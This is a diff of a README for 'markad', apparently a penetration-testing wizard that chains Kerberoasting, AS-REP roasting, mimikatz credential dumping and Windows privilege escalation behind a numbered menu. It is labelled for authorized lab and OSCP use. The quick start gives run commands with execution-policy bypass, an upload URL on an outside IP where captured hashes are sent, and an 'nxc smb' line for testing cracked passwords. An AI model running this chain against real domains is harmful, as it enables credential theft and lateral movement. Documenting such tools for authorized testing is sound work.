@@ -1,12 +1,13 @@
 # markad
 
-One-stop AD attack wizard. Runs [markroast](../markroast) (Kerberoasting +
-AS-REP roasting), [markkatz](../markkatz) (LSASS/SAM/DPAPI via mimikatz), and
-optionally [markpeas-win](../markpeas-win) (local privesc) as a single guided
-walkthrough instead of you running each by hand and stitching the results
-together yourself. It branches on what it actually finds — cracked
-Kerberoast/AS-REP creds, or local admin for markkatz — and tells you the
-exact next command either way, in plain English.
+One-stop AD attack wizard, driven by a numbered menu (in the spirit of
+[LFIRecon](../LFI/LFIRecon)'s wizard: pick a step, see a ✓ mark and a
+suggested next move, loop back). Runs [markroast](../markroast)
+(Kerberoasting + AS-REP roasting), [markkatz](../markkatz) (LSASS/SAM/DPAPI
+via mimikatz), and optionally [markpeas-win](../markpeas-win) (local
+privesc) — either individually or chained end-to-end via **[1] Full Auto**
+— instead of you running each by hand and stitching the results together
+yourself.
 
 > Authorized security testing / OSCP / HTB lab use only.
 
@@ -15,11 +16,14 @@ exact next command either way, in plain English.
 ## Quick start
 
 ```powershell
-# Guided walkthrough, asks before each expensive step
+# Numbered menu -- pick a step, or [1] for the full chain
 powershell -ep bypass -f markad.ps1
 
-# Fully automated: recon, roast, crack, dump creds if elevated -- no prompts
+# Fully automated: the same chain as [1], no menu, no prompts
 powershell -ep bypass -f markad.ps1 -Auto -Wordlist rockyou.txt
+
+# Force the menu even somewhere auto-detected as non-interactive
+powershell -ep bypass -f markad.ps1 -Wizard
 
 # hashcat isn't on the target -- have it print the exact upload command instead
 powershell -ep bypass -f markad.ps1 -UploadUrl http://10.10.14.3:8000/upload
@@ -31,9 +35,9 @@ powershell -ep bypass -f markad.ps1 -RubeusPath C:\Tools\Rubeus.exe -MimikatzPat
 powershell -ep bypass -f markad.ps1 -Man
 ```
 
-**Note:** PowerShell flags use a single dash (`-Man`), not double-dash
-(`--man`) like Linux CLI tools — a double-dash flag is silently ignored
-rather than erroring, which looks like it did nothing.
+**Note:** PowerShell flags use a single dash (`-Wizard`, `-Man`), not
+double-dash (`--wizard`, `--man`) like Linux CLI tools — a double-dash flag
+is silently ignored rather than erroring, which looks like it did nothing.
 
 markad expects `markroast.ps1`, `markkatz.ps1`, and `markpeas-win.ps1` either
 **next to this script** (drop all in the same folder on the target —
@@ -41,44 +45,69 @@ simplest for a real engagement) or at the sibling toolkit layout
 `..\markroast\markroast.ps1` / `..\markkatz\markkatz.ps1` /
 `..\markpeas-win\markpeas-win.ps1` (how this repo is laid out, for dev use).
 Override with `-RoastScript` / `-KatzScript` / `-PeasScript`. markpeas-win is
-optional — markad runs fully without it, just skips the auto-offer to run it.
+optional — markad runs fully without it, just tells you it's missing when
+`[5]`/Full Auto would have offered it.
 
-## What it does
+## The menu
 
-1. **Snapshot**: who you are, elevated or not, domain-joined or not.
-2. **Step 1 — Kerberoasting + AS-REP roasting** (both work as any domain
-   user, no admin needed):
-   - Runs `-Scope stats` first — free recon, no tickets requested.
-   - Asks (or, with `-Auto`, just proceeds) to request + crack tickets for
-     every Kerberoastable account, via markroast's RC4/AES-aware hashcat
-     export.
-   - Separately asks (or auto-proceeds) to also try **AS-REP roasting** —
-     a different attack surface (`DontRequirePreauth` accounts) that needs
-     no valid credentials at all, so it's offered even if Kerberoasting
-     found nothing.
-   - If hashcat isn't on this box (the normal case for a Windows target),
-     markroast prints the exact transfer command itself — pass `-UploadUrl`
-     so that's a ready-to-paste `iwr -Method Put` line instead of a manual
-     step you have to remember.
-3. **Step 2 — Credential dumping** (needs local admin):
-   - If elevated: runs markkatz across LSASS/SAM/DPAPI.
-   - If **not** elevated: instead of dead air, it checks whether Step 1
-     already cracked a password (from either roast type) and prints exactly
-     how to test that account for local admin
-     (`nxc smb ... -u <user> -p '<pass>'`) here or on other hosts. Either
-     way, it then asks (or auto-proceeds) to run **markpeas-win.ps1** for
-     ranked local privesc enumeration, if that script is available.
-4. **Summary**: what got cracked (Kerberoast + AS-REP combined), what got
-   dumped, a one-line verdict on whether you have anything usable yet, and —
-   this is the part that used to require scrolling back up through the whole
-   transcript — the exact `hashcat`/`iwr` command for every hash that's
-   still uncracked, reprinted at the very end.
+```
+  ==== markad :: main menu ====
+    [1] Full Auto        - Kerberoast -> AS-REP -> creds (if admin) -> privesc, chained
+    [2] Kerberoast only  - SPN accounts, any domain user
+    [3] AS-REP roast     - DontRequirePreauth, no creds needed at all
+    [4] Credential dump  - LSASS/SAM/DPAPI via mimikatz, needs local admin
+    [5] Local privesc    - markpeas-win.ps1 enumeration
+    [0] Summary + exit
+
+  Suggested next: [2] Kerberoast first -- free info, no admin needed
+```
+
+Every step run gets a `[done]` mark next to it on the next redraw, and the
+"Suggested next" line updates based on what's actually happened this
+session — the same accumulate-state-then-suggest pattern as LFIRecon's
+wizard, scaled down to markad's 4 real actions instead of 20+ sub-steps:
+
+1. Not roasted yet → suggests `[2]` (free, no admin needed, do it first).
+2. Roasted but not AS-REP'd → suggests `[3]` (cheap complementary check).
+3. Cracked a password but not admin → suggests testing it for local admin,
+   or `[5]` if nothing panned out.
+4. Became admin but haven't dumped creds → suggests `[4]`.
+5. Nothing left to try → points at `[0]` for the final summary.
+
+**`[1]` Full Auto** runs all four steps in sequence — this is exactly what
+`-Auto` does non-interactively, so testing one validates the other.
+
+## What each step does
+
+- **`[2]` Kerberoasting** (any domain user, no admin needed): `-Scope stats`
+  first for free recon, then asks (or auto-proceeds) to request + crack
+  tickets for every account, via markroast's RC4/AES-aware hashcat export.
+- **`[3]` AS-REP roasting** (no valid credentials needed at all): a
+  different attack surface (`DontRequirePreauth` accounts) — offered
+  regardless of whether Kerberoasting found anything.
+- **`[4]` Credential dumping** (needs local admin): runs markkatz if
+  elevated. If not, instead of dead air it checks whether roasting already
+  cracked a password and prints exactly how to test that account for local
+  admin (`nxc smb ... -u <user> -p '<pass>'`) here or on other hosts.
+- **`[5]` Local privesc**: runs markpeas-win.ps1 if available. Skips itself
+  with a note if you're already elevated — no point enumerating for privesc
+  you don't need.
+- If hashcat isn't on this box (the normal case for a Windows target),
+  markroast/markkatz print the exact transfer command themselves — pass
+  `-UploadUrl` so that's a ready-to-paste `iwr -Method Put` line instead of
+  a manual step you have to remember.
+
+The **final summary** (`[0]`, or printed automatically after `-Auto`/Full
+Auto) shows what got cracked (Kerberoast + AS-REP combined), what got
+dumped, and — the part that used to require scrolling back up through the
+whole transcript — the exact `hashcat`/`iwr` command for every hash that's
+still uncracked, reprinted at the very end.
 
 ## `-Man` mode: manual commands, nothing executed
 
 Pass `-Man` and markad prints the literal Rubeus/hashcat/mimikatz command
-sequence an auto run would use — one block per step, copy-paste ready — and
-exits without running or touching anything. Useful for:
+sequence the Full Auto chain would use — one block per step, copy-paste
+ready — and exits without running or touching anything. Useful for:
 - Typing each step yourself for OSCP-exam documentation or to learn the
   manual technique instead of relying on the wrapper.
 - A machine where the wrapper can't run for some reason (execution policy,
@@ -89,7 +118,8 @@ exits without running or touching anything. Useful for:
 
 | Flag | Purpose |
 |------|---------|
-| `-Auto` | Non-interactive: proceed through every step without prompting |
+| `-Wizard` | Force the numbered menu even if auto-detected as non-interactive (e.g. piped input) |
+| `-Auto` | Skip the menu; run the Full Auto chain once, no prompts |
 | `-Man` | Print the manual command sequence only; run nothing |
 | `-Wordlist <path>` | Passed through to markroast/markkatz for hash cracking, if hashcat is on this box |
 | `-UploadUrl <url>` | Passed through to markroast/markkatz -- when hashcat isn't found locally (the common case), they print the exact `iwr -Method Put` command to send hashes to this URL instead of leaving you to work it out |
@@ -109,7 +139,8 @@ re-run standalone so you can see the full error.
 ## Why not just merge markroast and markkatz into one file?
 
 They stay separate on purpose — they solve genuinely different problems
-(Kerberoasting needs no privilege at all; LSASS/SAM/DPAPI dumping needs
-local admin) and each is independently useful and testable on its own. markad
-is the glue that chains them for the common case, but if you already know
-which one you need, running it directly is still the fastest path.
+(Kerberoasting/AS-REP roasting need no privilege at all; LSASS/SAM/DPAPI
+dumping needs local admin) and each is independently useful and testable on
+its own. markad is the glue that chains them for the common case, but if you
+already know which one you need, running it directly is still the fastest
+path.
